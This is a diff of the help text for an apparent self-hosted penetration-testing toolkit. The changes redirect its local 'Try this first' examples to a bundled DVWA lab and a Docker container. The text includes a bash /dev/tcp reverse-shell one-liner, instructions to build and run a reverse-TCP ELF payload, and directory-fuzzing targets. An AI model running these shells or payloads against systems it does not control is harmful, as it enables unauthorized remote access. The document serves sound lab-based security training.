@@ -266,7 +266,7 @@
 
         <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
         <div class="space-y-2">
-          <p><span class="font-medium">Local:</span> In a WSL terminal, run <code>python3 -m http.server 9090</code>. Then in this form: target URL <code>http://127.0.0.1:9090/FUZZ</code>, wordlist <code>/data/wordlists/common.txt</code>. You'll see a few hits for things like <code>.git</code>, <code>.bashrc</code> if your WSL home dir has them.</p>
+          <p><span class="font-medium">Local:</span> Start the bundled DVWA lab target (see the "Practice lab target" section in the README). Then in this form: target URL <code>http://dvwa/FUZZ</code>, wordlist <code>/data/wordlists/common.txt</code>. You'll get hits for <code>login.php</code>, <code>setup.php</code>, <code>security.php</code> and other DVWA pages.</p>
           <p><span class="font-medium">Public:</span> Target <code>http://example.com/FUZZ</code> with the same wordlist. Most paths return 404; you'll see a 200 for <code>/</code> or similar.</p>
         </div>
       </details>
@@ -326,7 +326,7 @@
 
         <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
         <div class="space-y-2">
-          <p><span class="font-medium">Local (dir mode):</span> Spin up <code>python3 -m http.server 9090</code> in a WSL terminal. In this form: mode <code>dir</code>, target <code>http://127.0.0.1:9090/</code>, wordlist <code>/data/wordlists/common.txt</code>.</p>
+          <p><span class="font-medium">Local (dir mode):</span> Start the bundled DVWA lab target (see the README). In this form: mode <code>dir</code>, target <code>http://dvwa/</code>, wordlist <code>/data/wordlists/common.txt</code>. Cross-checks ffuf's hits — same <code>login.php</code>, <code>setup.php</code>, etc.</p>
           <p><span class="font-medium">Public (dns mode):</span> Mode <code>dns</code>, target <code>example.com</code>, wordlist <code>/usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt</code>.</p>
         </div>
       </details>
@@ -390,7 +390,7 @@
 
         <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
         <div class="space-y-2">
-          <p><span class="font-medium">Local:</span> Target URL <code>http://127.0.0.1:8000</code> (the toolkit itself). Should fingerprint as <code>uvicorn</code> or similar Python/ASGI server.</p>
+          <p><span class="font-medium">Local:</span> Target URL <code>http://dvwa</code> (the bundled lab target; see the README). Should fingerprint as Apache / PHP / DVWA. Or point it at <code>http://127.0.0.1:8000</code> to fingerprint the toolkit's own uvicorn server.</p>
           <p><span class="font-medium">Public:</span> Target URL <code>https://example.com</code>. Returns minimal but real fingerprint info from a known stable target.</p>
         </div>
       </details>
@@ -482,7 +482,7 @@
 
         <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
         <div class="space-y-2">
-          <p><span class="font-medium">Local:</span> LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, language <code>bash</code>. Start the Listener tab on port 4444 first, then in another WSL terminal run the generated one-liner. You should see "[listener] connected" + a real shell prompt.</p>
+          <p><span class="font-medium">Local:</span> LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, language <code>bash</code>. Start the Listener tab on port 4444 first, then run the generated one-liner from a shell on a box you control. Simplest loopback test: <code>docker exec -it pentk bash</code> inside the pentk container itself — same box as the listener, so <code>127.0.0.1</code> reaches it. From a different box on your network (another container or lab VM), set LHOST to the pentk container's hostname <code>pentk</code> instead. You should see "[listener] connected" + a real shell prompt.</p>
           <p><span class="font-medium">Public:</span> LHOST = your Tailscale IP (auto-filled), LPORT <code>4444</code>. Same flow but the target on a different machine in your tailnet can reach you.</p>
         </div>
       </details>
@@ -539,7 +539,7 @@
 
         <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
         <div class="space-y-2">
-          <p><span class="font-medium">Local:</span> Payload <code>linux/x64/shell_reverse_tcp</code>, format <code>elf</code>, LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, filename <code>test.elf</code>. Start a listener on 4444, download the file, run <code>chmod +x test.elf && ./test.elf</code> in WSL. You should catch a shell.</p>
+          <p><span class="font-medium">Local:</span> Payload <code>linux/x64/shell_reverse_tcp</code>, format <code>elf</code>, LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, filename <code>test.elf</code>. Start a listener on 4444, download the file onto a box you control, then run <code>chmod +x test.elf && ./test.elf</code> from a shell there. Simplest loopback test: run it inside the pentk container itself (<code>docker exec -it pentk bash</code>) where <code>127.0.0.1</code> reaches the listener; from a different box, rebuild the payload with LHOST set to the pentk container's hostname <code>pentk</code>. You should catch a shell.</p>
           <p><span class="font-medium">Public:</span> Same but LHOST = your Tailscale IP. Drop the file on another tailnet box and run it there.</p>
         </div>
       </details>
@@ -615,7 +615,7 @@
 
         <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
         <div class="space-y-2">
-          <p><span class="font-medium">Local:</span> LPORT <code>4444</code>. Hit Start. Then in another WSL terminal: <code>bash -i &gt;&amp; /dev/tcp/127.0.0.1/4444 0&gt;&amp;1</code>. The black pane should fill with a bash prompt and respond to <code>whoami</code>, <code>ls</code>, etc.</p>
+          <p><span class="font-medium">Local:</span> LPORT <code>4444</code>. Hit Start. Then from a shell on a box you control, run <code>bash -i &gt;&amp; /dev/tcp/&lt;listener-host&gt;/4444 0&gt;&amp;1</code>. Simplest loopback test: <code>docker exec -it pentk bash</code> inside the pentk container itself and use <code>/dev/tcp/127.0.0.1/4444</code>; from another container or lab VM on your network, swap <code>127.0.0.1</code> for the pentk container's hostname <code>pentk</code>. The black pane should fill with a bash prompt and respond to <code>whoami</code>, <code>ls</code>, etc.</p>
           <p>(No public-target option — listener is by definition a local catcher.)</p>
         </div>
       </details>
